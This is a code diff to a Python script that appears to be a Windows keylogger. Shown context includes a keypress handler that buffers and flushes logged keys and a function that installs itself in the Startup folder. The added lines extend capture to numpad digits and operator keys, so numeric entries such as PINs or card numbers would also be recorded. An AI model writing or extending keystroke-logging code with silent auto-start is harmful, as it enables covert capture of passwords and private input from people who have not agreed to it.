@@ -22,6 +22,16 @@ SCRIPT_PATH   = os.path.abspath(sys.argv[0])      # full path to this running sc
 # Windows that are "the desktop" and should never count as fullscreen apps
 SHELL_CLASSES = {"Progman", "WorkerW", "Shell_TrayWnd", "Shell_SecondaryTrayWnd"}
 
+# Numpad virtual-key codes (only sent while NumLock is ON)
+NUMPAD_DIGITS = {
+    96: '0', 97: '1', 98: '2', 99: '3', 100: '4',
+    101: '5', 102: '6', 103: '7', 104: '8', 105: '9',
+}
+NUMPAD_SYMBOLS = {
+    106: 'numpad*', 107: 'numpad+', 109: 'numpad-',
+    110: 'numpad.', 111: 'numpad/',
+}
+
 # ==================== AUTO-START SETUP ====================
 def setup_auto_start():
     """One-time: create .bat + shortcut in Startup folder"""
@@ -173,6 +183,33 @@ def on_press(key):
         return
 
     try:
+        # Virtual-key code of the key (works for KeyCode and Key objects)
+        vk = getattr(key, 'vk', None)
+        if vk is None:
+            try:
+                vk = key.value.vk
+            except:
+                vk = None
+
+        # Numpad digits → log them as plain numbers
+        if vk in NUMPAD_DIGITS:
+            with buffer_lock:
+                key_buffer += NUMPAD_DIGITS[vk]
+                too_long = len(key_buffer) >= MAX_BUFFER
+
+            if too_long:
+                flush_key_buffer()
+            elif time.time() - last_flush > IDLE_FLUSH:
+                flush_key_buffer()
+            return
+
+        # Numpad operators / decimal point → inline marker
+        if vk in NUMPAD_SYMBOLS:
+            with buffer_lock:
+                key_buffer += f"[{NUMPAD_SYMBOLS[vk]}]"
+            flush_key_buffer()
+            return
+
         name = getattr(key, 'name', None)
 
         # Word / sentence boundaries
